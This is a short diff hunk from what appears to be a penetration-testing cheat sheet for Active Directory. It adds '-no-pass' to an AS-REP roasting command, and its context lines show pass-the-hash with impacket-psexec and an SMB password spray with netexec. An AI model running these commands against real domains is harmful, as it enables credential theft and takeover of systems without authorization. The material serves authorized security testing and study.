@@ -249,7 +249,7 @@ impacket-psexec '<DOMAIN>/Administrator@<DC_IP>' -hashes ':<NT_HASH>'
 ### AD Quick Checks (Run All of These)
 ```bash
 # AS-REP roast (no creds)
-impacket-GetNPUsers <DOMAIN>/ -dc-ip <DC_IP> -usersfile users.txt -format hashcat
+impacket-GetNPUsers <DOMAIN>/ -no-pass -dc-ip <DC_IP> -usersfile users.txt -format hashcat
 
 # Password spray
 netexec smb <DC_IP> -u users.txt -p 'Season2026!' --continue-on-success
